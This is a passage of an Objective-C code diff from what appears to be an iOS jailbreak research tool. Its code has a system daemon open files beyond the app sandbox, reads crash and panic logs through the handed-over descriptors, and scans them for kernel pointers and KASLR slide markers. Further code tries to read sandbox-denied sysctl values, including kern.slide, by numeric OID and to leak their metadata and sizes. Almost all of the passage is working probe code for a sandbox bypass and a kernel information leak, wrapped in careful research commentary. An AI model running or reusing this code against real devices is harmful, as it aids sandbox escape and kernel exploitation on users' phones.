+                        d89_res([NSString stringWithFormat:@"JB89-D: *** RELEAK FD OK [%@] (descriptor obtained; read result follows) ***",
+                                 d89_base]);
+
+                        struct stat d89_rst;
+                        memset(&d89_rst, 0, sizeof(d89_rst));
+                        int d89_rfr = fstat(d89_rfd, &d89_rst);
+                        if (d89_rfr == 0 && (d89_rst.st_mode & S_IFMT) == S_IFDIR) {
+                            d89_releak_dirs++;
+                            d89_say([NSString stringWithFormat:@"JB89-D: [%@] is a directory, skipping pread", d89_base], NO);
+                            close(d89_rfd);
+                            continue;
+                        }
+                        // Non-directory fd: this is what the verdict ladder reads,
+                        // so that a subdirectory whose NAME matched a hunted
+                        // pattern cannot manufacture D_RELEAK_FD_OK_NO_BYTES.
+                        d89_releak_file_fd_ok++;
+
+                        memset(d89_buf, 0, d89_cap);
+                        errno = 0;
+                        ssize_t d89_got = pread(d89_rfd, d89_buf, d89_cap, 0);
+                        int d89_perr = errno;
+                        close(d89_rfd);     // exactly one close on every D3 path
+
+                        // Clamp: every index below derives from this length, so it
+                        // is forced into the buffer before anything uses it.
+                        if (d89_got < 0) d89_got = -1;
+                        if (d89_got > (ssize_t)d89_cap) d89_got = (ssize_t)d89_cap;
+
+                        if (d89_got <= 0) {
+                            // Still a positive channel result: emitted through the
+                            // reserved budget, not buried under the 45-line cap.
+                            d89_res([NSString stringWithFormat:@"JB89-D: *** OPENED BUT EMPTY [%@] pread=%zd errno=%d (%s) channel worked, no bytes ***",
+                                     d89_base, d89_got, d89_perr, strerror(d89_perr)]);
+                            continue;
+                        }
+
+                        size_t d89_len = (size_t)d89_got;
+                        if (d89_len > d89_cap) d89_len = d89_cap;
+
+                        d89_releak_ok++;
+                        d89_bytes_read += (int)d89_len;
+                        // truncated= is only meaningful when fstat actually
+                        // succeeded: with a failed fstat, d89_rst is all zeroes and
+                        // the old code printed size=0 truncated=NO, i.e. it claimed
+                        // a complete read of a file whose size it never learned.
+                        // The interpretation section reads truncated= to decide
+                        // whether a markers=0 result is conclusive, so the unknown
+                        // case is labelled as unknown and the size reported as -1.
+                        NSString *d89_trunc = (d89_rfr != 0) ? @"UNKNOWN-fstat-failed"
+                                              : (((off_t)d89_len < d89_rst.st_size) ? @"YES" : @"NO");
+                        d89_res([NSString stringWithFormat:@"JB89-D: *** RELEAK READ OK [%@] fstat=%d size=%lld read=%zu truncated=%@ ***",
+                                 d89_base, d89_rfr,
+                                 (d89_rfr == 0) ? (long long)d89_rst.st_size : -1LL,
+                                 d89_len, d89_trunc]);
+
+                        // first 64 bytes as hex (diagnostic, capped)
+                        NSMutableString *d89_hex = [NSMutableString string];
+                        size_t d89_hn = (d89_len < 64) ? d89_len : 64;
+                        for (size_t d89_h = 0; d89_h < d89_hn; d89_h++) {
+                            [d89_hex appendFormat:@"%02x", (unsigned)d89_buf[d89_h]];
+                        }
+                        d89_say([NSString stringWithFormat:@"JB89-D: [%@] hex64=%@", d89_base, d89_hex], NO);
+
+                        // uint64_t word scan at EVERY 4-BYTE offset over the whole
+                        // region read. 4-byte stride because a 64-bit pointer
+                        // inside a JSON/plist blob is not guaranteed to be 8-byte
+                        // aligned. 256 KiB / 4 = 65536 iterations of pure memcpy,
+                        // no syscalls.
+                        int d89_fh = 0;
+                        for (size_t d89_o = 0; d89_o + 8 <= d89_len; d89_o += 4) {
+                            if ((d89_o & 0xFFFFu) == 0 && isr_stopped()) break;
+                            uint64_t d89_wd = 0;
+                            memcpy(&d89_wd, d89_buf + d89_o, 8);
+                            uint64_t d89_top = d89_wd >> 40;
+                            if (d89_top == 0xFFFFFEULL || d89_top == 0xFFFFFFULL) {
+                                d89_fh++;
+                                d89_kptr_hits++;
+                                if (d89_fh <= 4) {
+                                    d89_say([NSString stringWithFormat:@"JB89-D: [%@] KPTR off=%zu w=0x%016llx",
+                                             d89_base, d89_o, (unsigned long long)d89_wd], NO);
+                                }
+                            }
+                        }
+                        if (d89_fh > 4) {
+                            d89_say([NSString stringWithFormat:@"JB89-D: [%@] (%d more KPTR words counted silently)",
+                                     d89_base, d89_fh - 4], NO);
+                        }
+
+                        // ASCII marker scan over the whole region, on raw bytes so
+                        // text encoding never matters: the .ips embeds the paniclog
+                        // inside JSON and the labels come from XNU
+                        // panic_display_kernel_aslr(). Up to 3 occurrences per
+                        // marker per file. No marker in the list is a substring of
+                        // another, so no double counting.
+                        NSData *d89_d = [NSData dataWithBytesNoCopy:d89_buf
+                                                             length:d89_len
+                                                       freeWhenDone:NO];
+                        for (NSString *d89_mk in d89_markers) {
+                            if (isr_stopped()) break;
+                            NSData *d89_md2 = [d89_mk dataUsingEncoding:NSASCIIStringEncoding];
+                            if (!d89_md2) continue;
+
+                            NSUInteger d89_from = 0;
+                            int d89_occ = 0;
+                            while (d89_occ < 3 && d89_from < d89_len) {
+                                NSRange d89_rg = [d89_d rangeOfData:d89_md2
+                                                            options:0
+                                                              range:NSMakeRange(d89_from, d89_len - d89_from)];
+                                if (d89_rg.location == NSNotFound) break;
+                                d89_occ++;
+                                d89_markers_found++;
+
+                                NSUInteger d89_ws = (d89_rg.location > 64) ? (d89_rg.location - 64) : 0;
+                                NSUInteger d89_we = d89_rg.location + d89_rg.length + 256;
+                                if (d89_we > d89_len) d89_we = d89_len;
+                                if (d89_ws > d89_we) d89_ws = d89_we;
+
+                                NSMutableString *d89_win = [NSMutableString string];
+                                for (NSUInteger d89_wi = d89_ws; d89_wi < d89_we; d89_wi++) {
+                                    uint8_t d89_ch = d89_buf[d89_wi];
+                                    [d89_win appendFormat:@"%c",
+                                     (d89_ch >= 0x20 && d89_ch < 0x7f) ? (char)d89_ch : '.'];
+                                }
+
+                                // THE positive result of this vector. Reserved
+                                // budget, so D1 can never have consumed it.
+                                d89_res([NSString stringWithFormat:@"JB89-D: *** MARKER '%@' at off=%lu in %@ ***",
+                                         d89_mk, (unsigned long)d89_rg.location, d89_base]);
+                                d89_res([NSString stringWithFormat:@"JB89-D: window=%@", d89_win]);
+                                d89_res(@"JB89-D: CAVEAT: a panic log describes a boot session that has ALREADY ENDED.");
+                                d89_res(@"JB89-D: CAVEAT: KASLR is re-rolled every boot, so this slide is NOT the running kernel's.");
+                                d89_res(@"JB89-D: CAVEAT: recorded only as proof the channel works, never as a live slide.");
+
+                                if ([d89_evidence count] < 60) {
+                                    [d89_evidence addObject:[NSString stringWithFormat:@"%@|%@|%lu|%@",
+                                                             d89_base, d89_mk,
+                                                             (unsigned long)d89_rg.location, d89_win]];
+                                }
+                                d89_from = d89_rg.location + d89_rg.length;
+                            }
+                        }
+                    }
+                }
+                free(d89_buf);          // reached on every path that allocated
+                d89_buf = NULL;
+            }
+
+            d89_note([NSString stringWithFormat:@"JB89-D: D3 done. fd_ok=%d (files=%d dirs=%d) read_ok=%d of %d tried bytes=%d kptr=%d markers=%d",
+                      d89_releak_fd_ok, d89_releak_file_fd_ok, d89_releak_dirs,
+                      d89_releak_ok, d89_releak_tried,
+                      d89_bytes_read, d89_kptr_hits, d89_markers_found]);
+            if (d89_res_quiet > 0) {
+                d89_note([NSString stringWithFormat:@"JB89-D: WARNING %d D3 result lines (RELEAK / MARKER / window / CAVEAT) exceeded the %d-line reserved budget and were counted only",
+                          d89_res_quiet, d89_res_cap]);
+                d89_note(@"JB89-D: WARNING a marker window may be missing from this log; check d_evidence and d_markers_found in the checkpoint JSON");
+            }
+
+            // ── .ErrorReturn distribution over every D3 attempt ──────────────
+            // Sorted NUMERICALLY, not by the decimal text of signed codes: a
+            // lexicographic sort puts "-17913" before "-12203" and interleaves
+            // the local sentinels by accident. This table is the headline
+            // measurement and should read in numeric order.
+            d89_note(@"JB89-D: --- .ErrorReturn distribution over the D3 re-leak attempts ---");
+            NSArray *d89_ekeys = [[d89_errDist allKeys] sortedArrayUsingComparator:
+                                  ^NSComparisonResult(id d89_e1, id d89_e2) {
+                long long d89_v1 = [(NSString *)d89_e1 longLongValue];
+                long long d89_v2 = [(NSString *)d89_e2 longLongValue];
+                if (d89_v1 == d89_v2) return NSOrderedSame;
+                return (d89_v1 < d89_v2) ? NSOrderedAscending : NSOrderedDescending;
+            }];
+            for (NSString *d89_ek2 in d89_ekeys) {
+                long long d89_code = [d89_ek2 longLongValue];
+                NSString *d89_mean2 = @"unknown";
+                if (d89_code == 0)            d89_mean2 = @"SUCCESS_FD_OBTAINED";
+                else if (d89_code == -12203)  d89_mean2 = @"EXISTS_BUT_FORBIDDEN";
+                else if (d89_code == -17913)  d89_mean2 = @"NOT_FOUND_OR_BLOCKED";
+                else if (d89_code == 1)       d89_mean2 = @"local:XPC_TIMEOUT";
+                else if (d89_code == 2)       d89_mean2 = @"local:REPLY_NOT_DICTIONARY";
+                else if (d89_code == 3)       d89_mean2 = @"local:MESSAGE_CREATE_FAILED";
+                else if (d89_code == 4)       d89_mean2 = @"local:NOT_ATTEMPTED";
+                else if (d89_code == 5)       d89_mean2 = @"local:DETAILS_BUT_NO_FD";
+                else if (d89_code == 6)       d89_mean2 = @"local:ERRCODE_UNREADABLE";
+                else if (d89_code == 7)       d89_mean2 = @"daemon:NO_STREAM_AND_NO_ERRCODE";
+                else if (d89_code == 8)       d89_mean2 = @"local:DETAILS_NOT_DICTIONARY";
+                d89_note([NSString stringWithFormat:@"JB89-D: errcode %@ (%@) x%d",
+                          d89_ek2, d89_mean2, [d89_errDist[d89_ek2] intValue]]);
+            }
+
+            if (d89_markers_found > 0) {
+                d89_dverdict = @"D_MARKERS_FOUND_STALE_BOOT";
+            } else if (d89_releak_ok > 0) {
+                d89_dverdict = @"D_RELEAK_OK_NO_MARKERS";
+            } else if (d89_releak_file_fd_ok > 0) {
+                // Descriptors to NON-directory candidates were handed over but
+                // yielded no bytes. This is NOT "re-leak denied" and must not be
+                // reported as such: the daemon opened the file under its own
+                // profile, which is the channel result that matters.
+                d89_dverdict = @"D_RELEAK_FD_OK_NO_BYTES";
+            } else if (d89_panic_candidates > 0) {
+                d89_dverdict = @"D_ENUMERATED_RELEAK_DENIED";
+            } else if (d89_entries > 0) {
+                d89_dverdict = @"D_ENUMERATED_NO_CANDIDATES";
+            } else {
+                d89_dverdict = @"D_NO_ENTRIES";
+            }
+        }
+
+        // ── D teardown: cancel THEN release; never release a live resumed conn ─
+        // Releasing the last reference to a resumed, un-cancelled connection is
+        // libxpc API misuse and aborts. If cancel is unavailable, LEAK rather
+        // than abort. Pending reply handlers are safe across this: they touch
+        // only heap-promoted __block slots and by-value function pointers, and
+        // libxpc hands them XPC_ERROR_CONNECTION_INVALID, which every handler
+        // here tolerates.
+        if (d89_conn) {
+            if (d89_xCancel && d89_xRelease) {
+                d89_xCancel(d89_conn);
+                d89_xRelease(d89_conn);
+            } else {
+                d89_note(@"JB89-D: xpc_connection_cancel/release unavailable; connection deliberately leaked");
+            }
+            d89_conn = NULL;
+        }
+
+        d89_note([NSString stringWithFormat:@"JB89-D: VERDICT=%@ entries=%d candidates=%d subdirs=%d fd_ok=%d releak_ok=%d",
+                  d89_dverdict, d89_entries, d89_panic_candidates, d89_subdirs,
+                  d89_releak_fd_ok, d89_releak_ok]);
+        d89_note([NSString stringWithFormat:@"JB89-D: NOTE a kernel panic log was %@ among the names enumerated",
+                  (d89_panic_candidates > 0) ? @"MATCHED by at least one hunted pattern" : @"NOT matched by any hunted pattern"]);
+        d89_note([NSString stringWithFormat:@"JB89-D: log budget: diagnostics %d/%d used %d suppressed; hunted %d individual %d batched %d LOST; results %d/%d used %d suppressed",
+                  d89_lines, d89_line_cap, d89_quiet,
+                  d89_hunt_lines, d89_hunt_quiet, d89_hunt_lost,
+                  d89_res_lines, d89_res_cap, d89_res_quiet]);
+
+        results[@"d_entries"]            = @(d89_entries);
+        results[@"d_panic_candidates"]   = @(d89_panic_candidates);
+        results[@"d_subdirs"]            = @(d89_subdirs);
+        results[@"d_both"]               = @(d89_both);
+        results[@"d_releak_ok"]          = @(d89_releak_ok);
+        results[@"d_releak_fd_ok"]       = @(d89_releak_fd_ok);
+        results[@"d_releak_file_fd_ok"]  = @(d89_releak_file_fd_ok);
+        results[@"d_dirfds"]             = @(d89_dirfds);
+        results[@"d_dirs"]               = @(d89_dirs);
+        results[@"d_other"]              = @(d89_other);
+        results[@"d_badnames"]           = @(d89_badnames);
+        results[@"d_unknown_dtype"]      = @(d89_unknown_dtype);
+        results[@"d_releak_tried"]       = @(d89_releak_tried);
+        results[@"d_releak_dirs"]        = @(d89_releak_dirs);
+        results[@"d_bytes_read"]         = @(d89_bytes_read);
+        results[@"d_read_cap"]           = @(256 * 1024);
+        results[@"d_kptr_hits"]          = @(d89_kptr_hits);
+        results[@"d_markers_found"]      = @(d89_markers_found);
+        results[@"d_xpc_calls"]          = @(d89_xpc_calls);
+        results[@"d_lines_quiet"]        = @(d89_quiet);
+        results[@"d_hunt_batched"]       = @(d89_hunt_quiet);
+        results[@"d_hunt_lost"]          = @(d89_hunt_lost);
+        results[@"d_res_quiet"]          = @(d89_res_quiet);
+        results[@"d_candidates_hot"]     = @([d89_candsHi count]);
+        results[@"d_verdict"]            = d89_dverdict;
+        results[@"d_prefix_table"]       = [d89_prefixFreq copy];
+        results[@"d_err_dist"]           = [d89_errDist copy];
+        if ([d89_cands count] > 0)     results[@"d_candidates"] = [d89_cands copy];
+        if ([d89_subdirAbs count] > 0) results[@"d_subdir_paths"] = [d89_subdirAbs copy];
+        if ([d89_evidence count] > 0)  results[@"d_evidence"] = [d89_evidence copy];
+        // ═══════════════════════ end VECTOR D ═══════════════════════════════
+        // =====================================================================================
+        // VECTOR E - READ THE DENIED LEAVES BY OID INSTEAD OF BY NAME
+        //
+        // Hypothesis under test: sysctlbyname() and sysctl() reach the kernel through
+        // different front doors, so a leaf that answers EPERM by NAME might answer by OID.
+        //
+        // EXPECTED RESULT: FAILURE. Written down BEFORE the run so a negative is read as the
+        // answer and not as a bug. In XNU bsd/kern/kern_newsysctl.c, sysctl_root() is the
+        // single chokepoint for BOTH front doors. When the request arrived by OID
+        // (string_is_canonical == false) sysctl_root REBUILDS the dotted namestring while it
+        // walks the tree - strlcat of each matched oid_name with '.' separators, then snprintf
+        // of any leftover numeric components - and only THEN calls
+        // mac_system_check_sysctlbyname(cred, namestring, name, namelen, oldptr, oldlen,
+        // newptr, newlen). The MAC hook therefore sees the same canonical name either way.
+        // The by-OID path is not a hole; it is the same hole with the name reconstructed for
+        // it. Cost of proving that: ~7 syscalls per target. Worth measuring, not assuming.
+        //
+        // Second, smaller hypothesis, NOT expected to fail the same way: the sysctl META nodes
+        // are separate OIDs with their own names. A query to {0,4,1,182} is resolved by
+        // sysctl_root to the handler at sysctl.oidfmt and the MAC hook is handed the string
+        // "sysctl.oidfmt.1.182", NOT "kern.slide". A profile that denies sysctl-read for
+        // kern.slide need not deny sysctl.oidfmt. So the leaf's DECLARED TYPE, WIDTH and
+        // DESCRIPTION may well be readable while its VALUE is not. That is a small information
+        // leak and it is what steps 5 and 6 hunt.
+        //
+        // Third: a SIZE query (oldp == NULL) is answered by sysctl_old_user(), which does
+        // "req->oldidx += l; if (req->oldptr == USER_ADDR_NULL) return 0;" - it accumulates
+        // the length without copying anything, and userland_sysctl() reports req.oldidx back
+        // through oldlenp. That is a different branch from a data read, so a size that arrives
+        // while the read is DENIED is a real (if tiny) leak. The MAC check still precedes the
+        // handler, so EPERM remains the expected answer.
+        //
+        // GROUND TRUTH for kern.slide, apple-oss-distributions/xnu, bsd/kern/kern_sysctl.c:
+        //     STATIC int sysctl_slide(...) { uint32_t slide; slide = vm_kernel_slide ? 1 : 0;
+        //                                    return sysctl_io_number(req, slide, sizeof(int), NULL, NULL); }
+        //     SYSCTL_PROC(_kern, OID_AUTO, slide, CTLTYPE_INT | CTLFLAG_RD | CTLFLAG_LOCKED,
+        //                 0, 0, sysctl_slide, "I", "");
+        // kern.slide is a BOOLEAN - "is KASLR on" - 4 bytes wide, fmt "I". It has NEVER
+        // carried the slide value. If this vector ever reads it the answer will be the integer
+        // 1, and 1 is not a slide. The slide-plausibility scan in step 7 runs anyway because
+        // the cost is nil and the point is to record what the bytes actually were. Step 5 is
+        // the independent check: if OIDFMT reports CTLTYPE_INT with fmt "I", that confirms the
+        // 4-byte boolean on THIS build and closes the question. (kern.kernel_slide, the
+        // SYSCTL_QUAD that does export vm_kernel_slide raw, lives inside
+        // "#if DEBUG || DEVELOPMENT" / "#if defined(__arm64__)" - which is exactly why JB88
+        // saw ENOENT for it on this RELEASE kernel.)
+        //
+        // All calls are reads: newp is NULL and newlen is 0 at every single call site, so the
+        // CTLFLAG_WR write path in sysctl_root is never entered. sysctl(), sysctlbyname() and
+        // sysctlnametomib() are SDK-declared in <sys/sysctl.h> - called directly, no dlsym, no
+        // typedef, none of them variadic. sysctlnametomib()'s *sizep is in ELEMENTS, not bytes
+        // (SDK: int *__counted_by(*sizep); Libc gen/FreeBSD/sysctlnametomib.c does the
+        // *= sizeof(int) itself).
+        //
+        // ===== RECONCILED AUDIT FIXES (both auditors' findings carried) ======================
+        //  A1/A2 #1 (both, merged): the verdict asserted a CONJUNCTION the code never measured.
+        //      "BY_OID_READ_WORKED" means by-OID returned bytes AND the same leaf is refused
+        //      by NAME, but only the first half was measured; the second was inherited from
+        //      JB88 - which established EPERM-by-name for kern.slide ONLY. For kern.bootargs /
+        //      kern.uuid / kern.bootsessionuuid JB88 established that name->OID RESOLUTION
+        //      worked, a different fact; kern.uuid and kern.bootsessionuuid are plain
+        //      SYSCTL_STRING(CTLFLAG_RD|CTLFLAG_LOCKED) leaves an app profile routinely
+        //      permits. So every target now gets a sysctlbyname() CONTROL read IN THIS RUN
+        //      (step 3), and e89_bypass counts only (by-OID rc==0 && by-NAME denied).
+        //  A2 #2: the size-query "leak" was gated on (read_rc != 0), i.e. on ANY failure.
+        //      ENOMEM (value wider than the buffer) followed by a good size query is the
+        //      documented two-call sysctl idiom; ENOENT on security.mac.sandbox (a
+        //      handler-less NODE) is an absence, not a refusal. Now gated on EPERM/EACCES.
+        //  A2 #3: a read returning rc==0 with len==0 incremented nothing, so a
+        //      successful-but-empty read collapsed to NO_BYPASS while the log line said
+        //      SUCCEEDED. e89_readOk now counts rc==0 separately from e89_valueBytes.
+        //  A2 #4: the {0,1} name round-trip was stored and never compared. It is the only
+        //      check that the OID names the leaf we think it names - which matters exactly on
+        //      the fallback path, where a stale OID_AUTO number would attribute another leaf's
+        //      bytes to this name. It now runs BEFORE the reads, is strcmp'd against the
+        //      target, and anything not kernel-resolved or round-trip-verified cannot count.
+        //  A1 #2: e89_hex() gained an explicit cap argument. The 64-byte cap is right for a
+        //      log line and WRONG for the STORED row: kern.bootargs is BOOT_LINE_LENGTH (1024)
+        //      bytes wide and the checkpoint JSON is the durable record of the one result that
+        //      would falsify the prediction. Rows get cap 0 (uncapped); log lines get 64.
+        //  A1 #3: the step-7 u64 scan routed every NON-match through the UNCAPPED channel with
+        //      no isr_stopped() check - up to 255 log()+fsync pairs (each a main-thread
+        //      SwiftUI @State append plus a scrollTo) in precisely the branch this vector
+        //      exists to reach. That is the watchdog hazard of house rule 8. Misses are now
+        //      capped and counted; HITS stay uncapped (the JB88 lesson is about never hiding a
+        //      positive, not about uncapping the negatives).
+        //  A1 #4: e89_kindStr() silently dropped every oid_kind bit it does not name, and the
+        //      commonest such bit is always set: CTLFLAG_PERMANENT (0x00200000) is applied by
+        //      XNU's __SYSCTL_OID macro to every registered leaf but sits inside
+        //      "#if XNU_KERNEL_PRIVATE" so it is absent from the iOS SDK. The decoder now
+        //      accumulates a known-bits mask and prints the residue, and #ifdef-guards
+        //      CTLFLAG_PERMANENT / CTLFLAG_LEGACY_EXPERIMENT / CTLFLAG_EXPERIMENT.
+        //  A1 #5: slide candidates went into ONE overwritten row key, so with more than one
+        //      candidate the counter and the stored evidence disagreed. Now an array.
+        //  A1 #6: only the UPPER bound on the resolved OID length was checked. XNU rejects
+        //      both ends - "if (uap->namelen > CTL_MAXNAME || uap->namelen < 2) return EINVAL"
+        //      (bsd/kern/kern_newsysctl.c) - so a one-component resolve would have produced a
+        //      structural EINVAL that the table renders identically to a sandbox refusal.
+        //  A2 #5: headers and summaries went through log() only, so the on-disk log - the part
+        //      that survives a watchdog kill - had no legend and no VERDICT; the oidfmt
+        //      "rc=0 but SHORT" case is a SUCCESS (it proves the meta subtree is reachable)
+        //      yet was routed to the capped channel; e89_nameLen was never clamped or logged.
+        //  CONFLICT RESOLVED - verdict ladder: A1 added BY_OID_READ_OK_BY_NAME_TOO above
+        //      SIZE_QUERY_LEAK_ONLY; A2 added NO_BYPASS_SOME_LEAVES_NEVER_DENIED below
+        //      METADATA_ONLY_AS_PREDICTED. They name the same state. Kept A2's name (it says
+        //      WHY it is not a bypass) at A1's priority (above METADATA..., because metadata
+        //      almost always succeeds and would otherwise mask that reads succeeded), but
+        //      below SIZE_QUERY_LEAK_ONLY, since a size leak on a DENIED leaf is a security
+        //      fact and a readable leaf is not.
+        //  CONFLICT RESOLVED - slide scan: A2 left misses uncapped (watchdog hazard), A1
+        //      capped them citing house rule 8. A1 wins. A1 kept hex capped in rows, A2 did
+        //      not address it; A1's 3-argument e89_hex wins and is used at every call site.
+        //  ADDED while merging: e89_slide_found is itself gated on e89_trusted, so an
+        //      unverified OID cannot drive the SLIDE_CANDIDATE verdict. The bytes are still
+        //      logged uncapped, labelled unverified.
+        // =====================================================================================
+
+        // --- exported summary counters (shared scope; later blocks may read these) ----------
+        int e89_tries = 0, e89_ok = 0, e89_denied = 0, e89_slide_found = 0;
+
+        enum {
+            e89_CTL_SYSCTL  = 0,     // meta node (CTL_UNSPEC)
+            e89_META_NAME   = 1,     // {0,1} OID   -> dotted name
+            e89_META_OIDFMT = 4,     // {0,4} OID   -> int oid_kind, then NUL-term fmt
+            e89_META_DESCR  = 5,     // {0,5} OID   -> NUL-term description
+            e89_NTARGETS    = 5,
+            e89_MAXEXP      = 3,     // deepest hardcoded fallback OID (security.mac.sandbox)
+            e89_VALBUF      = 1024,  // BOOT_LINE_LENGTH is 1024; widest target by far
+            e89_METABUF     = 1024,
+            e89_HEXCAP      = 64,    // bytes of raw hex per LOG LINE (rows pass 0 = uncapped)
+            e89_LINECAP     = 45,    // house cap on CAPPED lines only; successes bypass it
+            e89_SCANCAP     = 16,    // capped non-matching offsets in the step-7 u64 scan
+            e89_OIDSLOTS    = 24     // 2x headroom over CTL_MAXNAME (12 on Darwin)
+        };
+        // Loud build failure rather than a silent stack overflow if the SDK ever disagrees.
+        _Static_assert(e89_OIDSLOTS >= CTL_MAXNAME + 2, "VECTOR E: qOid too small for meta prefix");
+        _Static_assert(CTL_MAXNAME == 12, "VECTOR E: CTL_MAXNAME changed from the Darwin value");
+
+        const uint64_t e89_SLIDE_GRANULE = 0x200000ULL;    // arm64 kernel slide granule (2 MB)
+        const uint64_t e89_SLIDE_MAX     = 0x40000000ULL;  // 1 GB: above this it is not a slide
+
+        __block int e89_lines = 0;
+        __block int e89_suppressed = 0;
+
+        // Capped channel: routine rows, denials, and the uninteresting remainder of any scan.
+        // Always mirrored to disk even when the in-app line is suppressed.
+        void (^e89_emit)(NSString *) = ^(NSString *e89_msg) {
+            if (!e89_msg) { return; }
+            if (e89_lines < (int)e89_LINECAP) { log(e89_msg); }
+            else { e89_suppressed++; }
+            e89_lines++;
+            isr_append_log(@"JB89-followup.log", e89_msg);
+        };
+        // Uncapped channel. LESSON FROM JB88: a blanket cap hid 62 of 102 entries and destroyed
+        // the data the vector existed to collect. Anything that SUCCEEDED - the whole point of
+        // this vector - goes here and is never hidden. Nothing that merely reports a
+        // NON-result may use this channel (that is what let the old scan run 255 fsyncs).
+        void (^e89_emit_hot)(NSString *) = ^(NSString *e89_msg) {
+            if (!e89_msg) { return; }
+            log(e89_msg);
+            isr_append_log(@"JB89-followup.log", e89_msg);
+        };
+
+        // AUDIT FIX A1#2: explicit cap. e89_cap == 0 means "no cap" and is what the STORED
+        // rows use; log lines pass e89_HEXCAP so one line cannot blow up the SwiftUI append.
+        NSString *(^e89_hex)(const unsigned char *, size_t, size_t) = ^NSString *(const unsigned char *e89_p, size_t e89_n, size_t e89_cap) {
+            if (!e89_p || e89_n == 0) { return @"<0 bytes>"; }
+            size_t e89_show = (e89_cap > 0 && e89_n > e89_cap) ? e89_cap : e89_n;
+            NSMutableString *e89_s = [NSMutableString string];
+            for (size_t e89_q = 0; e89_q < e89_show; e89_q++) {
+                [e89_s appendFormat:@"%02x", (unsigned int)e89_p[e89_q]];
+            }
+            if (e89_show < e89_n) {
+                [e89_s appendFormat:@"..(%lu total)", (unsigned long)e89_n];
+            }
+            return e89_s;
+        };
+
+        NSString *(^e89_dot)(const int *, unsigned int) = ^NSString *(const int *e89_o, unsigned int e89_n) {
+            if (!e89_o || e89_n == 0) { return @"<none>"; }
+            NSMutableString *e89_s = [NSMutableString string];
+            for (unsigned int e89_q = 0; e89_q < e89_n; e89_q++) {
+                if (e89_q > 0) { [e89_s appendString:@"."]; }
+                [e89_s appendFormat:@"%d", e89_o[e89_q]];
+            }
+            return e89_s;
+        };
+
+        // Decode the oid_kind word that {0,4} returns. Every value is the SDK's own symbol
+        // from <sys/sysctl.h>; nothing here is hardcoded.
+        // AUDIT FIX A1#4: the residue of bits this decode does not know is now printed.
+        // CTLFLAG_PERMANENT (0x00200000) is inside "#if XNU_KERNEL_PRIVATE" in the header and
+        // so is NOT in the iOS SDK, yet XNU sets it on every SYSCTL_OID-registered leaf - a
+        // residue of 0x00200000 is therefore EXPECTED and is not an anomaly.
+        NSString *(^e89_kindStr)(unsigned int) = ^NSString *(unsigned int e89_k) {
+            unsigned int e89_t = e89_k & (unsigned int)CTLTYPE;
+            NSString *e89_tn = @"?";
+            if      (e89_t == (unsigned int)CTLTYPE_NODE)   { e89_tn = @"NODE"; }
+            else if (e89_t == (unsigned int)CTLTYPE_INT)    { e89_tn = @"INT"; }
+            else if (e89_t == (unsigned int)CTLTYPE_STRING) { e89_tn = @"STRING"; }
+            else if (e89_t == (unsigned int)CTLTYPE_QUAD)   { e89_tn = @"QUAD"; }
+            else if (e89_t == (unsigned int)CTLTYPE_OPAQUE) { e89_tn = @"OPAQUE"; }
+            unsigned int e89_known = (unsigned int)CTLTYPE;
+            NSMutableString *e89_f = [NSMutableString string];
+            if (e89_k & (unsigned int)CTLFLAG_RD)      { [e89_f appendString:@"|RD"]; }
+            if (e89_k & (unsigned int)CTLFLAG_WR)      { [e89_f appendString:@"|WR"]; }
+            if (e89_k & (unsigned int)CTLFLAG_NOLOCK)  { [e89_f appendString:@"|NOLOCK"]; }
+            if (e89_k & (unsigned int)CTLFLAG_ANYBODY) { [e89_f appendString:@"|ANYBODY"]; }
+            if (e89_k & (unsigned int)CTLFLAG_SECURE)  { [e89_f appendString:@"|SECURE"]; }
+            if (e89_k & (unsigned int)CTLFLAG_MASKED)  { [e89_f appendString:@"|MASKED"]; }
+            if (e89_k & (unsigned int)CTLFLAG_NOAUTO)  { [e89_f appendString:@"|NOAUTO"]; }
+            if (e89_k & (unsigned int)CTLFLAG_KERN)    { [e89_f appendString:@"|KERN"]; }
+            if (e89_k & (unsigned int)CTLFLAG_LOCKED)  { [e89_f appendString:@"|LOCKED"]; }
+            if (e89_k & (unsigned int)CTLFLAG_OID2)    { [e89_f appendString:@"|OID2"]; }
+            e89_known |= (unsigned int)CTLFLAG_RD | (unsigned int)CTLFLAG_WR |
+                         (unsigned int)CTLFLAG_NOLOCK | (unsigned int)CTLFLAG_ANYBODY |
+                         (unsigned int)CTLFLAG_SECURE | (unsigned int)CTLFLAG_MASKED |
+                         (unsigned int)CTLFLAG_NOAUTO | (unsigned int)CTLFLAG_KERN |
+                         (unsigned int)CTLFLAG_LOCKED | (unsigned int)CTLFLAG_OID2;
+#ifdef CTLFLAG_EXPERIMENT
+            if (e89_k & (unsigned int)CTLFLAG_EXPERIMENT) { [e89_f appendString:@"|EXPERIMENT"]; }
+            e89_known |= (unsigned int)CTLFLAG_EXPERIMENT;
+#endif
+#ifdef CTLFLAG_LEGACY_EXPERIMENT
+            if (e89_k & (unsigned int)CTLFLAG_LEGACY_EXPERIMENT) { [e89_f appendString:@"|LEGACY_EXPERIMENT"]; }
+            e89_known |= (unsigned int)CTLFLAG_LEGACY_EXPERIMENT;
+#endif
+#ifdef CTLFLAG_PERMANENT
+            if (e89_k & (unsigned int)CTLFLAG_PERMANENT) { [e89_f appendString:@"|PERMANENT"]; }
+            e89_known |= (unsigned int)CTLFLAG_PERMANENT;
+#endif
+            unsigned int e89_unk = e89_k & ~e89_known;
+            if (e89_unk != 0) {
+                [e89_f appendFormat:@"|unknown:0x%08x", e89_unk];
+            }
+            return [NSString stringWithFormat:@"%@%@", e89_tn, e89_f];
+        };
+
+        // Targets and the OIDs JB88 resolved on THIS device. The hardcoded pairs are a
+        // FALLBACK only - step 1 re-resolves every one at runtime, because OIDs assigned by
+        // OID_AUTO are linker-set order and can move between builds.
+        const char *e89_names[e89_NTARGETS] = {
+            "kern.slide", "kern.bootargs", "kern.uuid",
+            "kern.bootsessionuuid", "security.mac.sandbox"
+        };
+        const int e89_expOid[e89_NTARGETS][e89_MAXEXP] = {
+            { 1, 182,   0 }, { 1, 138,   0 }, { 1, 130,   0 },
+            { 1, 167,   0 }, { 101, 100, 122 }
+        };
+        const int e89_expLen[e89_NTARGETS] = { 2, 2, 2, 2, 3 };
+
+        NSMutableArray *e89_rows = [NSMutableArray array];
+        int e89_oidMismatches = 0, e89_resolveFails = 0;
+        int e89_readOk = 0, e89_valueBytes = 0, e89_sizeLeaks = 0;
+        int e89_fmtOk = 0, e89_descrOk = 0, e89_nameOk = 0;
+        int e89_byNameOk = 0, e89_byNameDenied = 0, e89_bypass = 0;
+        int e89_unverified = 0, e89_badOidLen = 0;
+        int e89_stoppedEarly = 0;
